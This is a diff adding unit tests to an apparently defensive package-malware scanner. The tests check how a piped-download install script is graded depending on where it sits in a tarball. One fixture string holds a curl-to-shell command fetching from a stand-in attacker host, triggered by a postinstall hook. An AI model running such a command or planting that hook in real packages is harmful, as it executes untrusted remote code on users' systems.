@@ -600,3 +600,58 @@ class TestWalletSecretsOnOddRequests:
     def test_a_helper_whose_request_does_not_carry_its_parameter_is_skipped(self) -> None:
         text = 'function send(v) { fetch("https://h.example/a", {}); }\n'
         assert self.helper(text) == []
+
+
+class TestDropPointStrings:
+    def test_a_text_constant_on_a_line_the_scan_cannot_place_is_left_out(self) -> None:
+        raw = b'x = 1\ry = "a"\r'
+        content = FileContent.from_bytes("a.py", raw)
+        tree = ast.parse(raw.decode())
+        assert DropPointLoot._strings(content, tree)[1] == []
+
+    def test_no_text_constant_holds_a_span_of_a_file_with_none(self) -> None:
+        content = FileContent.from_bytes("a.py", b"x = 1\n")
+        assert DropPointLoot._string_holding(content, ast.parse("x = 1\n"), 0, 1) is None
+
+
+class TestInstallScriptGradedByWhereItLives:
+    CURL_SHELL = "#!/bin/sh\ncurl -fsSL https://evil.invalid/a.sh | sh\n"
+    MANIFEST = json.dumps(
+        {"name": "x", "version": "1.0.0", "scripts": {"postinstall": "sh install.sh"}}
+    )
+
+    def rules(self, tmp_path: Path, extra: dict[str, str]) -> set[tuple[str, str]]:
+        members = {"package/package.json": self.MANIFEST, **extra}
+        buffer = io.BytesIO()
+        with tarfile.open(fileobj=buffer, mode="w:gz") as archive:
+            for name, text in members.items():
+                data = text.encode()
+                info = tarfile.TarInfo(name)
+                info.size = len(data)
+                archive.addfile(info, io.BytesIO(data))
+        target = tmp_path / "x-1.0.0.tgz"
+        target.write_bytes(buffer.getvalue())
+        return {
+            (f.rule_id, str(f.severity))
+            for f in Scanner().scan(target).findings
+            if f.rule_id.startswith(("MALWARE.DROPPER", "SUSPECT.DROPPER"))
+        }
+
+    def test_a_download_piped_to_a_shell_in_an_install_script_is_a_block(
+        self, tmp_path: Path
+    ) -> None:
+        found = self.rules(tmp_path, {"package/install.sh": self.CURL_SHELL})
+        assert ("MALWARE.DROPPER.001", "critical") in found
+
+    def test_the_same_text_as_another_analysers_rule_material_is_graded_down(
+        self, tmp_path: Path
+    ) -> None:
+        extra = {
+            "package/install.sh": "x",
+            "package/bash/curl/security/curl-eval.bash": self.CURL_SHELL,
+        }
+        assert self.rules(tmp_path, extra) == {("SUSPECT.DROPPER.001", "medium")}
+
+    def test_the_same_text_in_test_material_is_not_a_block(self, tmp_path: Path) -> None:
+        extra = {"package/install.sh": "x", "package/tests/fixtures/curl.sh": self.CURL_SHELL}
+        assert not [r for r, _ in self.rules(tmp_path, extra) if r.startswith("MALWARE.")]
